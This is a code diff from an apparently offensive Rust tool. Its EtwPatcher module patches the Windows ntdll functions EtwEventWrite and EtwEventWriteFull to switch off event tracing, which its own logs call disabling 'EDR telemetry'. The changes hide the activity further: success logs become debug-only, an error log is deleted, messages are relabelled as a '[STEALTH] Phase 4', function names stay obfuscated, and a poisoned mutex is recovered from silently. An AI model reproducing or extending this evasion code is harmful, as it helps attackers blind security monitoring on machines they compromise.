@@ -82,16 +82,18 @@ impl EtwPatcher {
     /// Patch all ETW functions
     #[cfg(target_os = "windows")]
     pub fn patch_all(&mut self) -> Result<(), String> {
-        info!("[ETW] Patching ETW telemetry functions...");
+        #[cfg(debug_assertions)]
+        log::debug!("[ETW] Patching ETW telemetry functions...");
         
         // Patch EtwEventWrite
         match self.patch_function(&obfstr::obfstr!("ntdll.dll"), &obfstr::obfstr!("EtwEventWrite")) {
             Ok(_) => {
                 self.etw_event_write_patched = true;
-                info!("[ETW]  EtwEventWrite patched");
+                #[cfg(debug_assertions)]
+                log::debug!("[ETW] EtwEventWrite patched");
             }
             Err(e) => {
-                warn!("[ETW]  EtwEventWrite patch failed: {}", e);
+                log::warn!("[STEALTH] Phase 4 partial: {} (continuing)", e);
             }
         }
 
@@ -99,15 +101,17 @@ impl EtwPatcher {
         match self.patch_function(&obfstr::obfstr!("ntdll.dll"), &obfstr::obfstr!("EtwEventWriteFull")) {
             Ok(_) => {
                 self.etw_event_write_full_patched = true;
-                info!("[ETW]  EtwEventWriteFull patched");
+                #[cfg(debug_assertions)]
+                log::debug!("[ETW] EtwEventWriteFull patched");
             }
             Err(e) => {
-                debug!("[ETW] EtwEventWriteFull not found or failed: {}", e);
+                log::debug!("[ETW] EtwEventWriteFull not found or failed: {}", e);
             }
         }
 
         if self.etw_event_write_patched {
-            info!("[ETW]  ETW patching complete - EDR telemetry disabled");
+            #[cfg(debug_assertions)]
+            log::debug!("[ETW] ETW patching complete");
             Ok(())
         } else {
             Err("Failed to patch any ETW functions".to_string())
@@ -199,7 +203,12 @@ static ETW_PATCHER: std::sync::Mutex<Option<EtwPatcher>> = std::sync::Mutex::new
 /// Initialize and patch ETW (call once at startup)
 #[cfg(target_os = "windows")]
 pub fn patch_etw() -> Result<EtwPatchStatus, String> {
-    let mut guard = ETW_PATCHER.lock().map_err(|e| format!("Mutex poisoned: {}", e))?;
+    // Recover from a poisoned mutex (previous unsafe panic) instead of propagating error
+    let mut guard = ETW_PATCHER.lock()
+        .unwrap_or_else(|poisoned| {
+            log::warn!("[ETW] Mutex was poisoned by previous panic — recovering");
+            poisoned.into_inner()
+        });
 
     if let Some(ref patcher) = *guard {
         if patcher.is_patched() {
@@ -219,7 +228,6 @@ pub fn patch_etw() -> Result<EtwPatchStatus, String> {
             Ok(status)
         }
         Err(e) => {
-            error!("[ETW] Patching failed: {}", e);
             *guard = Some(patcher);
             Err(e)
         }
@@ -240,19 +248,20 @@ pub fn is_etw_patched() -> bool {
 pub fn init() -> bool {
     match patch_etw() {
         Ok(EtwPatchStatus::Patched) => {
-            info!("[ETW]  ETW telemetry disabled");
+            #[cfg(debug_assertions)]
+            log::debug!("[ETW] ETW telemetry disabled");
             true
         }
         Ok(EtwPatchStatus::AlreadyPatched) => {
-            debug!("[ETW] Already patched");
+            log::debug!("[ETW] Already patched");
             true
         }
         Ok(EtwPatchStatus::NotWindows) => {
-            debug!("[ETW] Not on Windows");
+            log::debug!("[ETW] Not on Windows");
             true
         }
         Ok(EtwPatchStatus::Failed) | Err(_) => {
-            warn!("[ETW]  Failed to patch ETW");
+            log::warn!("[STEALTH] Phase 4 patch failed (non-critical)");
             false
         }
     }
